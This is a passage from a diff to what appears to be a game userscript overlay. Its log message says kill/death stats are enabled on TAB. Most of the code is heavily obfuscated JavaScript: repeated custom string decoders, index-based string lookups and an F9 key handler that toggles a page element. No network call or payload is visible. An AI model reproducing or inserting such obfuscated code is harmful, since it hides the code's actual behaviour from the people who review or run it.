hOK0I7C=esX8RD.indexOf(NzULmZ[ItIcMD]);if(hOK0I7C===-kp4TXV[0x1])continue;if(r81Ru7<kp4TXV[0x0]){r81Ru7=hOK0I7C}else{wHGQMU1(r81Ru7+=hOK0I7C*kp4TXV[0xc],hHDKJR|=r81Ru7<<JqeSC4,JqeSC4+=(r81Ru7&kp4TXV[0xd])>kp4TXV[0xe]?kp4TXV[0xf]:kp4TXV[0x10]);do{wHGQMU1(EfqGrDH.push(hHDKJR&kp4TXV[0x3]),hHDKJR>>=kp4TXV[0x2],JqeSC4-=kp4TXV[0x2])}while(JqeSC4>kp4TXV[0x9]);r81Ru7=-kp4TXV[0x1]}}if(r81Ru7>-kp4TXV[0x1]){EfqGrDH.push((hHDKJR|r81Ru7<<JqeSC4)&kp4TXV[0x3])}return xB72kk(EfqGrDH)}function hOK0I7C(FPw80r){if(typeof AYo6kZf[FPw80r]===kp4TXV[0x5]){return AYo6kZf[FPw80r]=ItIcMD(e6mxGM[FPw80r])}return AYo6kZf[FPw80r]}if(EfqGrDH(0x161)in FOtUZK){TcMbhyc()}function TcMbhyc(){}hHDKJR[hOK0I7C(0x164)]===hOK0I7C(0x165)?0x0:(clearInterval(XccGFqR),xbgi5sf=hOK0I7C(0x166),dch0KZ())}}catch(error){wHGQMU1(xbgi5sf=esX8RD(0x167),dch0KZ())}},0x7d0)}catch(error){wHGQMU1(xbgi5sf=esX8RD(kp4TXV[0x3a]),dch0KZ())}}document[ItIcMD(0x168)]?yVCLcUM():document[ItIcMD(kp4TXV[0x3b])](ItIcMD(0x169),yVCLcUM);function wHGQMU1(){wHGQMU1=function(){}}document[ItIcMD(kp4TXV[0x3b])](ItIcMD(kp4TXV[0x3c]),FPw80r=>{function esX8RD(FPw80r){var esX8RD="&dYBnqsCgRk~01T$H2[_SGJ>{8If3U*+PzNF\"@9c;Ky}|po,X/QD)lO6`5xhwvVb?E%L!:AZarmeiW^(j<4u.#=7M]t",NzULmZ,Gj0_x3,EfqGrDH,hHDKJR,JqeSC4,Cgp7qKG,XccGFqR;wHGQMU1(NzULmZ=""+(FPw80r||""),Gj0_x3=NzULmZ.length,EfqGrDH=[],hHDKJR=kp4TXV[0x0],JqeSC4=kp4TXV[0x0],Cgp7qKG=-kp4TXV[0x1]);for(XccGFqR=kp4TXV[0x0];XccGFqR<Gj0_x3;XccGFqR++){var AYo6kZf=esX8RD.indexOf(NzULmZ[XccGFqR]);if(AYo6kZf===-kp4TXV[0x1])continue;if(Cgp7qKG<kp4TXV[0x0]){Cgp7qKG=AYo6kZf}else{wHGQMU1(Cgp7qKG+=AYo6kZf*kp4TXV[0xc],hHDKJR|=Cgp7qKG<<JqeSC4,JqeSC4+=(Cgp7qKG&kp4TXV[0xd])>kp4TXV[0xe]?kp4TXV[0xf]:kp4TXV[0x10]);do{wHGQMU1(EfqGrDH.push(hHDKJR&kp4TXV[0x3]),hHDKJR>>=kp4TXV[0x2],JqeSC4-=kp4TXV[0x2])}while(JqeSC4>kp4TXV[0x9]);Cgp7qKG=-kp4TXV[0x1]}}if(Cgp7qKG>-kp4TXV[0x1]){EfqGrDH.push((hHDKJR|Cgp7qKG<<JqeSC4)&kp4TXV[0x3])}return xB72kk(EfqGrDH)}function NzULmZ(FPw80r){if(typeof AYo6kZf[FPw80r]===kp4TXV[0x5]){return AYo6kZf[FPw80r]=esX8RD(e6mxGM[FPw80r])}return AYo6kZf[FPw80r]}const Gj0_x3=document[ItIcMD(kp4TXV[0x3d])]&&document[ItIcMD(kp4TXV[0x3d])][ItIcMD(0x16b)];if(Gj0_x3&&new RegExp(NzULmZ(0x16c),"i")[NzULmZ(0x16d)](Gj0_x3)){return}if(FPw80r[NzULmZ(0x16e)]==="F9"){function EfqGrDH(FPw80r){var esX8RD="OyL4m9^Ss(5;VuU%T*H8C!$3,cbNzIfQ{>#l|[iYx.e?v_/6g:7+RB~\"h2`1}Ztw&]M)X0=E<@PkFDdJKpnAWGjraqo",NzULmZ,Gj0_x3,EfqGrDH,hHDKJR,JqeSC4,Cgp7qKG,XccGFqR;wHGQMU1(NzULmZ=""+(FPw80r||""),Gj0_x3=NzULmZ.length,EfqGrDH=[],hHDKJR=kp4TXV[0x0],JqeSC4=kp4TXV[0x0],Cgp7qKG=-kp4TXV[0x1]);for(XccGFqR=kp4TXV[0x0];XccGFqR<Gj0_x3;XccGFqR++){var AYo6kZf=esX8RD.indexOf(NzULmZ[XccGFqR]);if(AYo6kZf===-kp4TXV[0x1])continue;if(Cgp7qKG<kp4TXV[0x0]){Cgp7qKG=AYo6kZf}else{wHGQMU1(Cgp7qKG+=AYo6kZf*kp4TXV[0xc],hHDKJR|=Cgp7qKG<<JqeSC4,JqeSC4+=(Cgp7qKG&kp4TXV[0xd])>kp4TXV[0xe]?kp4TXV[0xf]:kp4TXV[0x10]);do{wHGQMU1(EfqGrDH.push(hHDKJR&kp4TXV[0x3]),hHDKJR>>=kp4TXV[0x2],JqeSC4-=kp4TXV[0x2])}while(JqeSC4>kp4TXV[0x9]);Cgp7qKG=-kp4TXV[0x1]}}if(Cgp7qKG>-kp4TXV[0x1]){EfqGrDH.push((hHDKJR|Cgp7qKG<<JqeSC4)&kp4TXV[0x3])}return xB72kk(EfqGrDH)}function hHDKJR(FPw80r){if(typeof AYo6kZf[FPw80r]===kp4TXV[0x5]){return AYo6kZf[FPw80r]=EfqGrDH(e6mxGM[FPw80r])}return AYo6kZf[FPw80r]}FPw80r[NzULmZ(0x16f)]();const JqeSC4=document[NzULmZ(0x170)](hHDKJR(0x171));if(!JqeSC4){return}if(JqeSC4[hHDKJR(kp4TXV[0x3e])][hHDKJR(kp4TXV[0x3f])]===hHDKJR(kp4TXV[0x40])){function Cgp7qKG(FPw80r){var esX8RD="^IcDUYM:Z$L%qSdGjwCN(mRJv4&@l#g`X3r)pkuF\"H;56V>st_QBhf2bE+i*aAx[Ke!T,P{W7.n]9?o8zO/~}=1<y0|",NzULmZ,Gj0_x3,EfqGrDH,hHDKJR,JqeSC4,Cgp7qKG,XccGFqR;wHGQMU1(NzULmZ=""+(FPw80r||""),Gj0_x3=NzULmZ.length,EfqGrDH=[],hHDKJR=kp4TXV[0x0],JqeSC4=kp4TXV[0x0],Cgp7qKG=-kp4TXV[0x1]);for(XccGFqR=kp4TXV[0x0];XccGFqR<Gj0_x3;XccGFqR++){var AYo6kZf=esX8RD.indexOf(NzULmZ[XccGFqR]);if(AYo6kZf===-kp4TXV[0x1])continue;if(Cgp7qKG<kp4TXV[0x0]){Cgp7qKG=AYo6kZf}else{wHGQMU1(Cgp7qKG+=AYo6kZf*kp4TXV[0xc],hHDKJR|=Cgp7qKG<<JqeSC4,JqeSC4+=(Cgp7qKG&kp4TXV[0xd])>kp4TXV[0xe]?kp4TXV[0xf]:kp4TXV[0x10]);do{wHGQMU1(EfqGrDH.push(hHDKJR&kp4TXV[0x3]),hHDKJR>>=kp4TXV[0x2],JqeSC4-=kp4TXV[0x2])}while(JqeSC4>kp4TXV[0x9]);Cgp7qKG=-kp4TXV[0x1]}}if(Cgp7qKG>-kp4TXV[0x1]){EfqGrDH.push((hHDKJR|Cgp7qKG<<JqeSC4)&kp4TXV[0x3])}return xB72kk(EfqGrDH)}function XccGFqR(FPw80r){if(typeof AYo6kZf[FPw80r]===kp4TXV[0x5]){return AYo6kZf[FPw80r]=Cgp7qKG(e6mxGM[FPw80r])}return AYo6kZf[FPw80r]}JqeSC4[XccGFqR(0x175)][XccGFqR(0x176)]=XccGFqR(0x177)}else{JqeSC4[hHDKJR(kp4TXV[0x3e])][hHDKJR(kp4TXV[0x3f])]=hHDKJR(kp4TXV[0x40])}}});
 
 (function () {
@@ -3839,4 +5717,5 @@ console.log('[DMN] Убийства и смерти по TAB включены');
     } else {
         document.addEventListener('DOMContentLoaded', createUI, { once: true });
     }
-})();
+})
+();
